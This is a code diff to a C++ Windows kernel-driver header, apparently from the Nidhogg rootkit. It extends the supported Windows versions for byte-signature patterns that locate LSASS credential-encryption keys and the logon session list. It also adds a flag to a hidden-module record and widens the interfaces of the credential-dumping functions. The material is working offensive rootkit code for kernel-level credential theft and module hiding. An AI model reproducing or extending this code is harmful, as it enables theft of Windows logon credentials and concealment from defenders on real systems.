@@ -28,7 +28,7 @@ constexpr UCHAR VPN_SHIFT = 32;
 
 constexpr UCHAR IvDesKeyLocation[] = { 0x33, 0xC0, 0x48, 0x8D, 0x15, 0xCC, 0xCC, 0xCC, 0x00, 0x21, 0x45 };
 constexpr Pattern IvDesKeyLocationPattern = {
-	{WIN_1507, WIN_11_25H2}, 
+	{WIN_1507, WIN_11_26H2}, 
 	sizeof(IvDesKeyLocation), 
 	IvDesKeyLocation, 
 	0xCC, 
@@ -56,7 +56,7 @@ constexpr Pattern LogonSessionListPatterns[] = {
 		false
 	},
 	{
-		{WIN_11_24H2, WIN_11_25H2}, 
+		{WIN_11_24H2, WIN_11_26H2}, 
 		sizeof(LogonSessionListPattern24H2), 
 		LogonSessionListPattern24H2, 
 		0xCC, 
@@ -68,18 +68,18 @@ constexpr SIZE_T LogonSessionListPatternCount = sizeof(LogonSessionListPatterns)
 
 constexpr UCHAR IvSignature[] = { 0x44, 0x8B, 0xC6, 0x48, 0x8D, 0x15 };
 constexpr Pattern IvSignaturePattern = {
-	{WIN_1507, WIN_11_25H2}, 
+	{WIN_1507, WIN_11_26H2}, 
 	sizeof(IvSignature), 
 	IvSignature, 
 	0xCC, 
 	6, 
 	false,
 	1,
-	{WIN_11_24H2, WIN_11_25H2, 10}
+	{WIN_11_24H2, WIN_11_26H2, 10}
 };
 constexpr UCHAR DesKeySignature[] = { 0x44, 0x8B, 0x4D, 0xD4, 0x48, 0x8D, 0x15 };
 constexpr Pattern DesKeySignaturePattern = {
-	{WIN_1507, WIN_11_25H2}, 
+	{WIN_1507, WIN_11_26H2}, 
 	sizeof(DesKeySignature), 
 	DesKeySignature, 
 	0xCC, 
@@ -108,6 +108,7 @@ struct HiddenModuleEntry {
 	PMMVAD_SHORT VadNode;
 	wchar_t* VadModuleName;
 	ULONG OriginalVadProtection;
+	bool PebRestored;
 };
 
 struct HiddenDriverEntry {
@@ -245,10 +246,12 @@ public:
 	NTSTATUS DumpCredentials(_Out_ IoctlCredentialsInfoSize* allocationSize);
 
 	_IRQL_requires_max_(APC_LEVEL)
-	NTSTATUS GetCredentials(_Inout_ IoctlCredentialsInformation* credentials);
+	NTSTATUS GetCredentials(_Inout_ IoctlCredentialsInformation* credentials,
+		_In_ KPROCESSOR_MODE outputMode = UserMode);
 
 	_IRQL_requires_max_(APC_LEVEL)
-	NTSTATUS GetCredentialsSize(_Inout_ IoctlCredentialsSize* credentialsSize);
+	NTSTATUS GetCredentialsSize(_Inout_ IoctlCredentialsSize* credentialsSize,
+		_In_ KPROCESSOR_MODE outputMode = UserMode, _In_ SIZE_T capacity = 0);
 };
 
 inline MemoryHandler* NidhoggMemoryHandler;
